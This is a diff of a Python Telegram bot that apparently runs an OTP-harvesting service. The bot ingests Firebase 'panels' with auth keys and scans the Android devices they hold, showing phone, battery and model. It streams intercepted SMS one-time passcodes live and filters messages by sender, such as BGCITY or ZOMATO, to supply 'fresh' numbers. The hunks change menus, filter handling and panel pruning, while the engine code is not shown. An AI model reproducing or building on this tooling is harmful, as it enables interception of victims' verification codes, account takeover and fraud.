         kb.add(ib("⏭ Any Message (*)", "filter_any_msg", "primary"), ib("❌ Cancel", "filter_menu", "danger"))
         safe_send_message(
             chat_id,
-            f"✅ <b>Sender Set:</b> <code>{html.escape(sender_val)}</code>\n\n"
+            f"✅ <b>Sender:</b> <code>{html.escape(sender_val)}</code>\n\n"
             "💬 <b>Step 2/3 — Message Keyword / Pattern likhein:</b>\n"
-            "• Example: <code>Reward Code</code> ya <code>OTP, verify</code> ya regex <code>re:\\b\\d{7}\\b</code>\n"
-            "• Ya <b>*</b> (Any Message) dabaye:",
+            "<i>Example: <code>OTP</code> ya <code>Reward Code, verify</code> ya <code>re:\\b\\d{7}\\b</code></i>",
             parse_mode="HTML",
             reply_markup=kb
         )
@@ -2118,23 +1982,17 @@ def handle_text(message):
         _ask_filter_mode(chat_id, sender_val, msg_val)
         return
 
-    # Direct Firebase URL detection
+    # Direct Firebase URL paste
     if "firebaseio.com" in low or "firebasedatabase.app" in low or "?s=" in low:
         added, dupes, total = _add_panels_from_text(raw_text)
         pop_state(user_id)
         if added > 0 and ENGINE_INSTANCE:
-            clear_prewarm_buffer()
             _fire_async(ENGINE_INSTANCE.scan_and_rank_all_devices())
-        kb = types.InlineKeyboardMarkup(row_width=2)
-        kb.add(ib("⚡ Extract Number", "extract_fresh", "success"), ib("📂 View Panels", "view_panels", "primary"))
-        kb.add(ib("🏠 Main Menu", "main_menu", "primary"))
         safe_send_message(
             chat_id,
-            f"✅ <b>Firebase Panels Processed!</b>\n"
-            f"🔍 Found: <code>{total}</code> | ➕ Added: <code>{added}</code> | ⚠️ Dupes: <code>{dupes}</code>\n"
-            f"📂 Total Panels: <code>{len(STORE['panels'])}</code>",
+            f"✅ <b>Panels Added:</b> <code>{added}</code> (Dupes: {dupes} | Total: <code>{len(STORE['panels'])}</code>)",
             parse_mode="HTML",
-            reply_markup=kb
+            reply_markup=get_reply_keyboard()
         )
         return
 
@@ -2144,20 +2002,18 @@ def handle_text(message):
         target = None
         if ENGINE_INSTANCE and ENGINE_LOOP:
             try:
-                target = _run_async(ENGINE_INSTANCE.lookup_phone_across_panels(ph), timeout=10)
+                target = _run_async(ENGINE_INSTANCE.lookup_phone_across_cache(ph), timeout=10)
             except Exception:
                 pass
         if target:
             tid = register_target(target)
             kb = types.InlineKeyboardMarkup(row_width=2)
             kb.add(ib("⚡ Stream Live OTP", f"stream:{tid}", "success"), ib("📩 Latest 5 Msg", f"fetch:{tid}", "primary"))
-            kb.add(ib("💓 Live Health", f"check:{tid}", "primary"), ib("🏠 Main Menu", "main_menu", "primary"))
+            kb.add(ib("💓 Live Health", f"check:{tid}", "primary"))
             safe_send_message(
                 chat_id,
-                f"📱 <b>NUMBER FOUND IN CACHE!</b>\n"
-                f"━━━━━━━━━━━━━━━━━━━━━━\n"
-                f"📞 <b>Phone:</b> <code>{ph}</code>\n"
-                f"🆔 <b>Device:</b> <code>{html.escape(target['cid'])}</code>\n"
+                f"📱 <b>NUMBER FOUND:</b> <code>{ph}</code>\n"
+                f"💓 <b>Health:</b> <code>{html.escape(target.get('vitality', {}).get('badge', 'Online'))}</code>\n"
                 f"🌐 <b>Panel:</b> <code>{html.escape(target['panel'])}</code>",
                 parse_mode="HTML",
                 reply_markup=kb
@@ -2165,13 +2021,12 @@ def handle_text(message):
         else:
             safe_send_message(
                 chat_id,
-                f"❌ Number <code>{ph}</code> abhi active rank/cache mein nahi mila. <b>🔄 Re-Scan Now</b> run karke check karein!",
-                parse_mode="HTML",
-                reply_markup=get_main_menu_keyboard()
+                f"❌ Number <code>{ph}</code> online cache mein nahi mila. <b>🔄 Re-Scan Online</b> dabakar refresh karein.",
+                parse_mode="HTML"
             )
         return
 
-    send_or_edit_main_menu(chat_id)
+    send_dashboard(chat_id, attach_reply_kb=True)
 
 
 def _ask_filter_mode(chat_id: int, sender_val: str, msg_val: str):
@@ -2181,13 +2036,8 @@ def _ask_filter_mode(chat_id: int, sender_val: str, msg_val: str):
     kb.add(ib("❌ Cancel", "filter_menu", "primary"))
     safe_send_message(
         chat_id,
-        "🎯 <b>Step 3/3 — Filter Action Select Karein:</b>\n"
-        "━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n"
-        f"🏢 <b>Sender:</b> <code>{html.escape(sender_val)}</code>\n"
-        f"💬 <b>Message:</b> <code>{html.escape(msg_val)}</code>\n"
-        "━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n"
-        "• <b>🚫 EXCLUDE:</b> Jis number pe yeh SMS pehle se aaya hai, usko <b>skip/filter out</b> karega.\n"
-        "• <b>✅ ONLY MATCH:</b> Sirf wahi number dega jinpe yeh Sender/Message aaya ho.",
+        "🎯 <b>Step 3/3 — Action Select Karein:</b>\n"
+        f"🏢 Sender: <code>{html.escape(sender_val)}</code> | 💬 Msg: <code>{html.escape(msg_val)}</code>",
         parse_mode="HTML",
         reply_markup=kb
     )
@@ -2209,9 +2059,9 @@ def handle_callback(call):
         return
 
     if data == "main_menu":
-        bot.answer_callback_query(call.id)
+        bot.answer_callback_query(call.id, "🔄 Updated")
         pop_state(user_id)
-        send_or_edit_main_menu(chat_id, msg_id)
+        send_dashboard(chat_id, msg_id)
         return
 
     if data == "extract_fresh":
@@ -2220,27 +2070,25 @@ def handle_callback(call):
         return
 
     if data == "live_radar":
-        bot.answer_callback_query(call.id, "🔄 Radar Refreshed")
+        bot.answer_callback_query(call.id, "🔄 Refreshed")
         send_live_radar_message(chat_id, msg_id)
         return
 
     if data == "live_rank":
-        bot.answer_callback_query(call.id)
+        bot.answer_callback_query(call.id, "🔄 Ranked")
         _send_live_rank_report(chat_id, msg_id)
         return
 
     if data == "rescan_now":
         if IS_SCANNING:
-            bot.answer_callback_query(call.id, "⏳ Scan already in progress!")
+            bot.answer_callback_query(call.id, "⏳ Scan already running!")
             return
-        bot.answer_callback_query(call.id, "🔄 Re-scanning panels...")
-        clear_prewarm_buffer()
+        bot.answer_callback_query(call.id, "🔄 Scanning online devices...")
         if ENGINE_INSTANCE:
             _fire_async(ENGINE_INSTANCE.scan_and_rank_all_devices(notify_chat=chat_id))
-        send_live_radar_message(chat_id, msg_id)
         return
 
-    # ── Filters Menu & Wizard ──
+    # ── Filters ──
     if data == "filter_menu":
         bot.answer_callback_query(call.id)
         pop_state(user_id)
@@ -2250,8 +2098,8 @@ def handle_callback(call):
     if data == "toggle_bigbon":
         STORE["bigbon_filter"] = not STORE.get("bigbon_filter", False)
         save_store()
-        clear_prewarm_buffer()
-        bot.answer_callback_query(call.id, f"Bigbon Filter: {'ON' if STORE['bigbon_filter'] else 'OFF'}")
+        rebuild_filtered_pools_from_cache()
+        bot.answer_callback_query(call.id, f"Bigbon: {'ON' if STORE['bigbon_filter'] else 'OFF'} ({STATS['total_live_numbers']} Live)")
         send_filter_menu_message(chat_id, msg_id)
         return
 
@@ -2262,11 +2110,8 @@ def handle_callback(call):
         kb.add(ib("⏭ Any Sender (*)", "filter_any_sender", "primary"), ib("❌ Cancel", "filter_menu", "danger"))
         safe_send_message(
             chat_id,
-            "🏢 <b>Step 1/3 — Sender Name / ID likhein:</b>\n\n"
-            "• Example: <code>BGCITY</code> ya <code>BIGBKT, ZOMATO</code>\n"
-            "• Ya 1-line shortcut bhejein: <code>SENDER | MESSAGE</code>\n"
-            "  <i>(e.g. <code>BGCITY | OTP</code>)</i>\n"
-            "• Ya kisi bhi sender ke liye <b>*</b> (Any Sender) dabaye:",
+            "🏢 <b>Step 1/3 — Sender likhein</b> (e.g. <code>BGCITY, BIGBKT</code>)\n"
+            "<i>Ya 1-line shortcut bhejein: <code>SENDER | MESSAGE</code></i>",
             parse_mode="HTML",
             reply_markup=kb
         )
@@ -2277,14 +2122,7 @@ def handle_callback(call):
         set_state(user_id, step="filter_msg", sender="*")
         kb = types.InlineKeyboardMarkup(row_width=2)
         kb.add(ib("⏭ Any Message (*)", "filter_any_msg", "primary"), ib("❌ Cancel", "filter_menu", "danger"))
-        safe_send_message(
-            chat_id,
-            "✅ <b>Sender Set:</b> <code>* (Any Sender)</code>\n\n"
-            "💬 <b>Step 2/3 — Message Keyword / Pattern likhein:</b>\n"
-            "• Example: <code>Reward Code</code> ya <code>7-digit</code> ya <code>re:\\b\\d{7}\\b</code>",
-            parse_mode="HTML",
-            reply_markup=kb
-        )
+        safe_send_message(chat_id, "💬 <b>Step 2/3 — Message Keyword likhein:</b>", parse_mode="HTML", reply_markup=kb)
         return
 
     if data == "filter_any_msg":
@@ -2301,7 +2139,7 @@ def handle_callback(call):
         sender_val = st.get("sender", "*")
         msg_val = st.get("msg", "*")
         if sender_val == "*" and msg_val == "*":
-            bot.answer_callback_query(call.id, "⚠️ Both Sender and Message cannot be *!")
+            bot.answer_callback_query(call.id, "⚠️ Both cannot be *!")
             return
         name = f"{sender_val if sender_val != '*' else 'ANY'} → {msg_val if msg_val != '*' else 'ANY'}"[:28]
         new_rule = {
@@ -2316,9 +2154,9 @@ def handle_callback(call):
         with DATA_LOCK:
             STORE.setdefault("custom_filters", []).append(new_rule)
         save_store()
-        clear_prewarm_buffer()
-        bot.answer_callback_query(call.id, f"✅ Filter Saved ({mode.upper()})! Buffer refreshing...")
-        send_filter_menu_message(chat_id)
+        rebuild_filtered_pools_from_cache()
+        bot.answer_callback_query(call.id, f"✅ Rule Saved! {STATS['total_live_numbers']} Live pass")
+        send_filter_menu_message(chat_id, msg_id)
         return
 
     if data.startswith("toggle_rule:"):
@@ -2329,8 +2167,8 @@ def handle_callback(call):
                     r["enabled"] = not r.get("enabled", True)
                     break
         save_store()
-        clear_prewarm_buffer()
-        bot.answer_callback_query(call.id, "🔄 Rule toggled! Buffer refreshing...")
+        rebuild_filtered_pools_from_cache()
+        bot.answer_callback_query(call.id, f"🔄 Toggled! {STATS['total_live_numbers']} Live pass")
         send_filter_menu_message(chat_id, msg_id)
         return
 
@@ -2339,70 +2177,29 @@ def handle_callback(call):
         with DATA_LOCK:
             STORE["custom_filters"] = [r for r in STORE.get("custom_filters", []) if r.get("id") != rid]
         save_store()
-        clear_prewarm_buffer()
-        bot.answer_callback_query(call.id, "🗑 Rule deleted!")
+        rebuild_filtered_pools_from_cache()
+        bot.answer_callback_query(call.id, "🗑 Deleted!")
         send_filter_menu_message(chat_id, msg_id)
         return
 
-    if data == "test_filters_now":
-        bot.answer_callback_query(call.id, "🔍 Testing sample batch against active filters...")
-        if not ENGINE_INSTANCE or not ENGINE_LOOP:
-            return
-        async def _test_batch():
-            if not RANKED_DEVICES:
-                await ENGINE_INSTANCE.scan_and_rank_all_devices()
-            with DATA_LOCK:
-                sample = list(RANKED_DEVICES[:12])
-            if not sample:
-                return 0, 0, []
-            res = await asyncio.gather(
-                *[ENGINE_INSTANCE.inspect_candidate_device(d, enforce_filters=True) for d in sample],
-                return_exceptions=True
-            )
-            passed, rejected = 0, 0
-            reasons = {}
-            for r in res:
-                if not isinstance(r, tuple):
-                    continue
-                if r[0] is not None:
-                    passed += 1
-                else:
-                    rejected += 1
-                    reasons[r[1]] = reasons.get(r[1], 0) + 1
-            return passed, rejected, list(reasons.items())[:5]
-        try:
-            passed, rejected, rlist = _run_async(_test_batch(), timeout=20)
-            rtxt = "\n".join(f"• <code>{html.escape(k)}</code>: {v}" for k, v in rlist) if rlist else "<i>No rejections</i>"
-            safe_send_message(
-                chat_id,
-                f"🔍 <b>FILTER TEST REPORT (Sample Batch)</b>\n"
-                f"━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n"
-                f"✅ <b>Passed:</b> <code>{passed}</code> | ❌ <b>Rejected:</b> <code>{rejected}</code>\n\n"
-                f"<b>Breakdown:</b>\n{rtxt}",
-                parse_mode="HTML",
-                reply_markup=get_main_menu_keyboard()
-            )
-        except Exception as e:
-            safe_send_message(chat_id, f"❌ Filter test error: <code>{html.escape(str(e))}</code>", parse_mode="HTML")
-        return
-
-    # ── Claimed Numbers & Streams ──
+    # ── Claimed & Streams ──
     if data == "menu_claimed":
         bot.answer_callback_query(call.id)
         send_claimed_menu(chat_id, msg_id)
         return
 
     if data == "refresh_claimed":
-        bot.answer_callback_query(call.id, "💓 Checking live vitality...")
+        bot.answer_callback_query(call.id, "💓 Checking vitality...")
         if ENGINE_INSTANCE and ENGINE_LOOP:
             async def _refresh():
                 with DATA_LOCK:
-                    items = list(CLAIMED_POOL[:15])
-                async def _upd(c):
-                    c["vitality"] = await ENGINE_INSTANCE.check_device_vitality(c.get("panel_entry") or c["panel"], c["cid"], c.get("sms_subpath"))
-                await asyncio.gather(*[_upd(c) for c in items], return_exceptions=True)
+                    items = list(CLAIMED_POOL[:12])
+                await asyncio.gather(
+                    *[ENGINE_INSTANCE.check_device_vitality(c.get("panel_entry") or c["panel"], c["cid"], c.get("sms_subpath")) for c in items],
+                    return_exceptions=True
+                )
             try:
-                _run_async(_refresh(), timeout=20)
+                res = _run_async(_refresh(), timeout=20)
             except Exception:
                 pass
         send_claimed_menu(chat_id, msg_id)
@@ -2422,7 +2219,7 @@ def handle_callback(call):
             finally:
                 conn.close()
         save_store()
-        bot.answer_callback_query(call.id, "🗑 Claimed list cleared!")
+        bot.answer_callback_query(call.id, "🗑 Claimed cleared!")
         send_claimed_menu(chat_id, msg_id)
         return
 
@@ -2433,7 +2230,7 @@ def handle_callback(call):
             bot.answer_callback_query(call.id, "⚠️ Session expired")
             return
         bot.answer_callback_query(call.id)
-        v = target.get("vitality", {"badge": "🟢 Active", "battery": "N/A", "model": "Android"})
+        v = target.get("vitality", {"badge": "🟢 Online", "battery": "N/A", "model": "Android"})
         if ENGINE_INSTANCE and ENGINE_LOOP:
             try:
                 v = _run_async(ENGINE_INSTANCE.check_device_vitality(target.get("panel_entry") or target["panel"], target["cid"], target.get("sms_subpath")), timeout=10)
@@ -2442,16 +2239,12 @@ def handle_callback(call):
                 pass
         kb = types.InlineKeyboardMarkup(row_width=2)
         kb.add(ib("⚡ Stream Live OTP", f"stream:{tid}", "success"), ib("📩 Latest 5 Msg", f"fetch:{tid}", "primary"))
-        kb.add(ib("💓 Re-Check Status", f"check:{tid}", "primary"), ib("📋 Claimed Pool", "menu_claimed", "primary"))
-        kb.add(ib("🏠 Main Menu", "main_menu", "primary"))
+        kb.add(ib("💓 Re-Check", f"check:{tid}", "primary"), ib("📋 Claimed", "menu_claimed", "primary"))
         safe_edit_or_send(
             chat_id, msg_id,
-            f"📱 <b>NUMBER MANAGEMENT</b>\n"
-            f"━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n"
-            f"📞 <b>Phone:</b> <code>{html.escape(target['phone'])}</code>\n"
-            f"💓 <b>Live Status:</b> <code>{html.escape(v['badge'])}</code>\n"
-            f"🔋 <b>Battery:</b> <code>{html.escape(str(v.get('battery', 'N/A')))}</code> | 📱 <code>{html.escape(str(v.get('model', 'Android')))}</code>\n"
-            f"🌐 <b>Panel:</b> <code>{html.escape(target['panel'])}</code>",
+            f"📱 <b>{html.escape(target['phone'])}</b>\n"
+            f"💓 {html.escape(v['badge'])} | 🔋 {html.escape(str(v.get('battery', 'N/A')))}\n"
+            f"📱 {html.escape(str(v.get('model', 'Android')))} | 🌐 <code>{html.escape(target['panel'])}</code>",
             reply_markup=kb
         )
         return
@@ -2460,31 +2253,16 @@ def handle_callback(call):
         tid = data.split(":", 1)[1]
         target = TARGET_REGISTRY.get(tid)
         if not target:
-            bot.answer_callback_query(call.id, "⚠️ Session expired")
+            bot.answer_callback_query(call.id, "⚠️ Expired")
             return
-        bot.answer_callback_query(call.id, "💓 Checking live status...")
-        v = target.get("vitality", {"badge": "N/A", "battery": "N/A", "model": "Android", "last_ts": 0})
+        v = target.get("vitality", {"badge": "N/A", "battery": "N/A", "model": "Android", "last_ts": 0.0})
         if ENGINE_INSTANCE and ENGINE_LOOP:
             try:
                 v = _run_async(ENGINE_INSTANCE.check_device_vitality(target.get("panel_entry") or target["panel"], target["cid"], target.get("sms_subpath")), timeout=10)
                 target["vitality"] = v
             except Exception:
                 pass
-        rel_str, exact_str = format_msg_time(v.get("last_ts", 0))
-        kb = types.InlineKeyboardMarkup(row_width=2)
-        kb.add(ib("⚡ Stream Live OTP", f"stream:{tid}", "success"), ib("📩 Latest 5 Msg", f"fetch:{tid}", "primary"))
-        kb.add(ib("🔄 Next Fresh Number", "extract_fresh", "success"), ib("📋 Claimed Pool", "menu_claimed", "primary"))
-        safe_send_message(
-            chat_id,
-            f"💓 <b>LIVE VITALITY STATUS</b>\n"
-            f"━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n"
-            f"📞 <b>Phone:</b> <code>{html.escape(target['phone'])}</code>\n"
-            f"📡 <b>Status:</b> <code>{html.escape(v['badge'])}</code>\n"
-            f"🔋 <b>Battery:</b> <code>{html.escape(str(v.get('battery', 'N/A')))}</code> | 📱 <code>{html.escape(str(v.get('model', 'Android')))}</code>\n"
-            f"🕒 <b>Last SMS:</b> <code>{exact_str} ({rel_str})</code>",
-            parse_mode="HTML",
-            reply_markup=kb
-        )
+        bot.answer_callback_query(call.id, f"{v['badge']} | 🔋 {v.get('battery', 'N/A')}", show_alert=True)
         return
 
     if data.startswith("stream:"):
@@ -2500,19 +2278,17 @@ def handle_callback(call):
                     ENGINE_LOOP.call_soon_threadsafe(t.cancel)
             ACTIVE_STREAMS.clear()
         if tid in ACTIVE_STREAMS:
-            bot.answer_callback_query(call.id, "⚡ Stream already active for this number!")
+            bot.answer_callback_query(call.id, "⚡ Stream already active!")
             return
 
         fut = asyncio.run_coroutine_threadsafe(ENGINE_INSTANCE.stream_device_otps(target, tid, chat_id), ENGINE_LOOP)
         ACTIVE_STREAMS[tid] = {"task": fut, "target": target, "started_at": time.time(), "hits": 0}
-        bot.answer_callback_query(call.id, f"🚀 Streaming +91{target['phone']}!")
+        bot.answer_callback_query(call.id, f"🚀 Streaming {target['phone']}!")
         kb = types.InlineKeyboardMarkup(row_width=2)
-        kb.add(ib("📩 Latest 5 Msg", f"fetch:{tid}", "primary"), ib("💓 Live Health", f"check:{tid}", "primary"))
-        kb.add(ib("🔄 Next Fresh Number", "extract_fresh", "success"), ib("⏹ Stop This Stream", f"stop_one:{tid}", "danger"))
+        kb.add(ib("📩 Latest 5 Msg", f"fetch:{tid}", "primary"), ib("⏹ Stop Stream", f"stop_one:{tid}", "danger"))
         safe_send_message(
             chat_id,
-            f"🚀 <b>Listening Live for</b> <code>{html.escape(target['phone'])}</code>...\n"
-            "Any incoming SMS / OTP will arrive here within 1 second!",
+            f"🚀 <b>Listening Live:</b> <code>{html.escape(target['phone'])}</code>",
             parse_mode="HTML",
             reply_markup=kb
         )
@@ -2524,26 +2300,15 @@ def handle_callback(call):
         if sinfo and sinfo.get("task") and ENGINE_LOOP:
             ENGINE_LOOP.call_soon_threadsafe(sinfo["task"].cancel)
         bot.answer_callback_query(call.id, "⏹ Stream stopped!")
-        send_or_edit_main_menu(chat_id)
-        return
-
-    if data == "stop_all_streams":
-        for sinfo in list(ACTIVE_STREAMS.values()):
-            t = sinfo.get("task")
-            if t and not t.done() and ENGINE_LOOP:
-                ENGINE_LOOP.call_soon_threadsafe(t.cancel)
-        ACTIVE_STREAMS.clear()
-        bot.answer_callback_query(call.id, "⏹ All streams stopped!")
-        send_live_radar_message(chat_id, msg_id)
         return
 
     if data.startswith("fetch:"):
         tid = data.split(":", 1)[1]
         target = TARGET_REGISTRY.get(tid)
         if not target or not ENGINE_INSTANCE or not ENGINE_LOOP:
-            bot.answer_callback_query(call.id, "⚠️ Session expired")
+            bot.answer_callback_query(call.id, "⚠️ Expired")
             return
-        bot.answer_callback_query(call.id, "📩 Fetching messages...")
+        bot.answer_callback_query(call.id, "📩 Fetching...")
         try:
             report = _run_async(
                 ENGINE_INSTANCE.fetch_latest_5_messages(
@@ -2561,20 +2326,11 @@ def handle_callback(call):
         safe_send_message(chat_id, report, parse_mode="HTML", reply_markup=kb)
         return
 
-    # ── Panels & Settings & Used ──
+    # ── Panels & Settings ──
     if data == "add_panel":
         bot.answer_callback_query(call.id)
         set_state(user_id, step="add_panel")
-        kb = types.InlineKeyboardMarkup()
-        kb.add(ib("🔙 Cancel / Main Menu", "main_menu", "primary"))
-        safe_send_message(
-            chat_id,
-            "📝 <b>Add Firebase Panels:</b>\n\n"
-            "• Firebase URLs paste karein (supports <code>url|||auth_key</code> &amp; <code>?s=base64</code>)\n"
-            "• Ya direct <b>.txt / .json file</b> upload karein!",
-            parse_mode="HTML",
-            reply_markup=kb
-        )
+        safe_send_message(chat_id, "📝 <b>Send Firebase URLs or .txt/.json file:</b>", parse_mode="HTML")
         return
 
     if data == "view_panels":
@@ -2582,29 +2338,45 @@ def handle_callback(call):
         send_panels_list_message(chat_id, msg_id)
         return
 
+    if data == "prune_locked_panels":
+        with DATA_LOCK:
+            before = len(STORE["panels"])
+            STORE["panels"] = [p for p in STORE["panels"] if _parse_panel_entry(p)[0] not in LOCKED_PANELS]
+            removed = before - len(STORE["panels"])
+            LOCKED_PANELS.clear()
+            STATS["locked_panels"] = 0
+        save_store()
+        _sync_panels_txt_file()
+        bot.answer_callback_query(call.id, f"🧹 Removed {removed} locked panels!")
+        send_panels_list_message(chat_id, msg_id)
+        return
+
     if data == "clear_panels_prompt":
         bot.answer_callback_query(call.id)
         kb = types.InlineKeyboardMarkup(row_width=2)
         kb.add(ib("⚠️ Yes, Clear All", "clear_panels_action", "danger"), ib("❌ Cancel", "view_panels", "primary"))
-        safe_edit_or_send(chat_id, msg_id, "⚠️ <b>Delete ALL loaded panels?</b>", reply_markup=kb)
+        safe_edit_or_send(chat_id, msg_id, "⚠️ <b>Delete ALL panels?</b>", reply_markup=kb)
         return
 
     if data == "clear_panels_action":
         with DATA_LOCK:
             STORE["panels"] = []
+            ALL_ONLINE_CACHE.clear()
             RANKED_DEVICES.clear()
             PREWARMED_QUEUE.clear()
+            STATS["total_online_raw"] = 0
+            STATS["total_live_numbers"] = 0
         save_store()
         _sync_panels_txt_file()
-        bot.answer_callback_query(call.id, "🗑 All panels cleared!")
-        send_or_edit_main_menu(chat_id, msg_id)
+        bot.answer_callback_query(call.id, "🗑 Panels cleared!")
+        send_dashboard(chat_id, msg_id)
         return
 
     if data == "clear_used":
         clear_used_numbers_db()
-        clear_prewarm_buffer()
-        bot.answer_callback_query(call.id, "🗑 Used numbers cleared!")
-        send_or_edit_main_menu(chat_id, msg_id)
+        rebuild_filtered_pools_from_cache()
+        bot.answer_callback_query(call.id, f"🗑 Used cleared! {STATS['total_live_numbers']} Live ready")
+        send_settings_menu(chat_id, msg_id)
         return
 
     if data == "settings_menu":
@@ -2613,20 +2385,12 @@ def handle_callback(call):
         return
 
     if data == "cycle_prewarm_target":
-        choices = [10, 15, 25, 40]
-        cur = STORE.get("prewarm_target", 15)
-        STORE["prewarm_target"] = choices[(choices.index(cur) + 1) % len(choices)] if cur in choices else 15
+        choices = [10, 20, 35, 50]
+        cur = STORE.get("prewarm_target", 20)
+        STORE["prewarm_target"] = choices[(choices.index(cur) + 1) % len(choices)] if cur in choices else 20
         save_store()
-        bot.answer_callback_query(call.id, f"⚡ Buffer set to {STORE['prewarm_target']}")
-        send_settings_menu(chat_id, msg_id)
-        return
-
-    if data == "cycle_max_devs":
-        choices = [50, 120, 250, 500]
-        cur = STORE.get("max_devs_per_panel", 120)
-        STORE["max_devs_per_panel"] = choices[(choices.index(cur) + 1) % len(choices)] if cur in choices else 120
-        save_store()
-        bot.answer_callback_query(call.id, f"📱 Max devs/panel: {STORE['max_devs_per_panel']}")
+        rebuild_filtered_pools_from_cache()
+        bot.answer_callback_query(call.id, f"⚡ Buffer: {STORE['prewarm_target']}")
         send_settings_menu(chat_id, msg_id)
         return
 
@@ -2636,23 +2400,6 @@ def handle_callback(call):
         STORE["concurrency"] = choices[(choices.index(cur) + 1) % len(choices)] if cur in choices else 250
         save_store()
         bot.answer_callback_query(call.id, f"🚀 Concurrency: {STORE['concurrency']}")
-        send_settings_menu(chat_id, msg_id)
-        return
-
-    if data == "cycle_recency":
-        choices = [24, 48, 72, 168]
-        cur = STORE.get("recency_hours", 72)
-        STORE["recency_hours"] = choices[(choices.index(cur) + 1) % len(choices)] if cur in choices else 72
-        save_store()
-        bot.answer_callback_query(call.id, f"🕒 Lookback: {STORE['recency_hours']}h")
-        send_settings_menu(chat_id, msg_id)
-        return
-
-    if data == "toggle_online_only":
-        STORE["online_only"] = not STORE.get("online_only", False)
-        save_store()
-        clear_prewarm_buffer()
-        bot.answer_callback_query(call.id, f"💓 Online Only: {'ON' if STORE['online_only'] else 'OFF'}")
         send_settings_menu(chat_id, msg_id)
         return
 
@@ -2666,7 +2413,7 @@ def handle_callback(call):
     if data == "toggle_auto_prewarm":
         STORE["auto_prewarm"] = not STORE.get("auto_prewarm", True)
         save_store()
-        bot.answer_callback_query(call.id, f"🔁 Auto Prewarm: {'ON' if STORE['auto_prewarm'] else 'OFF'}")
+        bot.answer_callback_query(call.id, f"🔁 Auto Scan: {'ON' if STORE['auto_prewarm'] else 'OFF'}")
         send_settings_menu(chat_id, msg_id)
         return
 
@@ -2684,7 +2431,7 @@ def start_web_server():
             self.send_response(200)
             self.send_header("Content-type", "text/plain")
             self.end_headers()
-            self.wfile.write(b"Fresh Number & OTP Pro V4 is alive and running!")
+            self.wfile.write(b"Fresh Number & OTP Pro V5 is alive!")
 
         def log_message(self, format, *args):
             return
@@ -2707,14 +2454,11 @@ if __name__ == "__main__":
     start_engine_loop()
     threading.Thread(target=start_web_server, daemon=True).start()
 
-    print("🤖 Fresh Number & OTP Pro V4 start ho raha hai...")
-    print(f"   Admin ID: {ADMIN_USER_ID}")
-    print(f"   Loaded Panels: {len(STORE['panels'])} | Custom Filters: {len(STORE['custom_filters'])}")
-    print(f"   Used Numbers: {len(USED_NUMBERS)} | Claimed Pool: {len(CLAIMED_POOL)}")
+    print("🤖 Fresh Number & OTP Pro V5 start ho raha hai...")
+    print(f"   Admin ID: {ADMIN_USER_ID} | Panels: {len(STORE['panels'])} | Filters: {len(STORE['custom_filters'])}")
 
     try:
         bot.delete_webhook(drop_pending_updates=True)
-        print("🧹 Pending Telegram updates cleared.")
     except Exception:
         try:
             bot.remove_webhook()
@@ -2723,13 +2467,7 @@ if __name__ == "__main__":
 
     target_chat = CURRENT_CHAT_ID or STORE.get("last_chat_id") or ADMIN_USER_ID
     try:
-        safe_send_message(
-            target_chat,
-            "🚀 <b>Fresh Number &amp; OTP Pro V4 Online!</b>",
-            parse_mode="HTML",
-            reply_markup=get_reply_keyboard()
-        )
-        send_or_edit_main_menu(target_chat)
+        send_dashboard(target_chat, attach_reply_kb=True)
     except Exception:
         pass
 
@@ -2739,12 +2477,11 @@ if __name__ == "__main__":
             break
         except ApiTelegramException as e:
             if getattr(e, "error_code", None) == 409:
-                print("⚠️  Telegram 409 Conflict: waiting 15s for previous instance to exit...")
+                print("⚠️ Telegram 409 Conflict: waiting 15s...")
                 time.sleep(15)
                 continue
             elif getattr(e, "error_code", None) == 429:
                 retry_after = getattr(e, "result_json", {}).get("parameters", {}).get("retry_after", 10)
-                print(f"⚠️  Telegram Rate Limit (429)! Waiting {retry_after}s...")
                 time.sleep(min(retry_after, 30))
             else:
                 logger.error(f"Polling ApiTelegramException: {e}")
@@ -2754,5 +2491,5 @@ if __name__ == "__main__":
             print("\n👋 Bot stopped.")
             break
         except Exception as e:
-            logger.error(f"Unexpected polling error: {e}")
+            logger.error(f"Polling error: {e}")
             time.sleep(3)
